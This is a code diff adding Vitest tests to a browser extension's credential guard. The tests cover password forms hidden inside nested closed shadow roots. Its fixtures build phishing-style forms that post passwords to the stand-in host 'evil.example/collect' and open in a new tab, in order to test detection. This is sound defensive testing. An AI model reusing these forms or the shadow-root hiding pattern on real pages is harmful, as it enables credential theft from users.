@@ -84,6 +84,8 @@ import {
 import { analyzePageContent } from "../extension/src/content/content_analyzer";
 import { checkSRI } from "../extension/src/content/sri_checker";
 
+import { shadowOf } from "./helpers/shadow-roots";
+
 const mockGetSettings = vi.mocked(getCredentialSettings);
 const mockGetTrusted = vi.mocked(getTrustedDomains);
 const mockAddTrusted = vi.mocked(addTrustedDomain);
@@ -1814,6 +1816,116 @@ describe("credential_guard", () => {
       const input = createPasswordInput();
       await expect(dispatchPaste(input)).resolves.toBeInstanceOf(Event);
       expect(mockNotice).not.toHaveBeenCalled();
+    });
+  });
+
+  describe("a password form inside web components (#1228)", () => {
+    const trustedEvent = (type: string): Event => {
+      const event = new Event(type, { bubbles: true, composed: true });
+      Object.defineProperty(event, "isTrusted", { value: true });
+      return event;
+    };
+
+    /** One closed root inside another, as a component library nests them. */
+    function nestedForm(target = "_blank"): HTMLFormElement {
+      const host = document.body.appendChild(document.createElement("div"));
+      const inner = host.attachShadow({ mode: "closed" }).appendChild(document.createElement("div"));
+      const root = inner.attachShadow({ mode: "closed" });
+      root.innerHTML = `<form action="https://evil.example/collect" target="${target}"><input type="password"><button></button></form>`;
+      return root.querySelector("form")!;
+    }
+
+    /**
+     * Each root sees the next component as the event's target. happy-dom does not
+     * retarget (e2e/shadow-password-form.spec.ts covers one real event), so every
+     * component gets its own.
+     */
+    function goIn(form: HTMLFormElement, event: () => Event = () => trustedEvent("click")): void {
+      const inner = (form.getRootNode() as ShadowRoot).host;
+      (inner.getRootNode() as ShadowRoot).host.dispatchEvent(event());
+      inner.dispatchEvent(event());
+    }
+
+    beforeEach(() => {
+      vi.stubGlobal("chrome", { ...globalThis.chrome, dom: { openOrClosedShadowRoot: shadowOf } });
+    });
+    afterEach(() => {
+      vi.unstubAllGlobals();
+    });
+
+    it.each(["focusin", "click", "input"])("holds one that opens a new tab, once the person's %s went in", async (type) => {
+      const form = nestedForm();
+      const page = vi.fn();
+      form.addEventListener("submit", page);
+      goIn(form, () => trustedEvent(type));
+      const event = await dispatchSubmit(form);
+      expect(event.defaultPrevented).toBe(true);
+      expect(page, "the page's listener waits for the decision").not.toHaveBeenCalled();
+      expect(mockComputeRisk).toHaveBeenCalledWith(expect.objectContaining({ actionUrl: "https://evil.example/collect" }));
+    });
+
+    it.each([
+      ["the page points it at a new tab in its own listener", (form: HTMLFormElement) => {
+        form.addEventListener("submit", () => { form.target = "_blank"; });
+      }],
+      ["its button names the new tab", (form: HTMLFormElement) => {
+        form.querySelector("button")!.setAttribute("formtarget", "_blank");
+      }],
+    ])("holds one when %s", async (_name, arrange) => {
+      const form = nestedForm("");
+      arrange(form);
+      goIn(form);
+      expect((await dispatchSubmit(form, form.querySelector("button")!)).defaultPrevented).toBe(true);
+      expect(mockComputeRisk).toHaveBeenCalledTimes(1);
+    });
+
+    it("sends an approved one once", async () => {
+      mockShouldPrompt.mockReturnValue(false);
+      const form = nestedForm();
+      const page = vi.fn();
+      form.addEventListener("submit", page);
+      goIn(form);
+      const resend = vi.spyOn(HTMLFormElement.prototype, "requestSubmit").mockImplementation(function (this: HTMLFormElement) {
+        this.dispatchEvent(new SubmitEvent("submit", { bubbles: true, cancelable: true }));
+      });
+      await dispatchSubmit(form);
+      await flushMicrotasks();
+      expect(resend).toHaveBeenCalledTimes(1);
+      expect(page).toHaveBeenCalledTimes(1);
+      expect(mockComputeRisk).toHaveBeenCalledTimes(1);
+    });
+
+    it.each(["", "_self", "_TOP"])("leaves one that loads in this tab (target %j) to the navigate backstop", async (target) => {
+      const form = nestedForm(target);
+      goIn(form);
+      expect((await dispatchSubmit(form)).defaultPrevented).toBe(false);
+    });
+
+    it("leaves a submit alone that the page handles itself", async () => {
+      const form = nestedForm();
+      form.getRootNode().addEventListener("submit", (e) => e.preventDefault(), true);
+      goIn(form);
+      await dispatchSubmit(form);
+      expect(mockComputeRisk).not.toHaveBeenCalled();
+    });
+
+    it("leaves a form of the page alone that is shown inside the component", async () => {
+      const form = nestedForm();
+      goIn(form);
+      // The window judged it already. happy-dom has no slots, so the event is handed over.
+      const outside = createPasswordForm("https://evil.example/collect");
+      outside.target = "_blank";
+      const passing = new Event("submit", { cancelable: true });
+      Object.defineProperty(passing, "target", { value: outside });
+      form.getRootNode().dispatchEvent(passing);
+      await flushMicrotasks();
+      expect(mockComputeRisk).not.toHaveBeenCalled();
+    });
+
+    it("ignores an event the page made up", async () => {
+      const form = nestedForm();
+      goIn(form, () => new Event("click", { bubbles: true, composed: true }));
+      expect((await dispatchSubmit(form)).defaultPrevented).toBe(false);
     });
   });
 
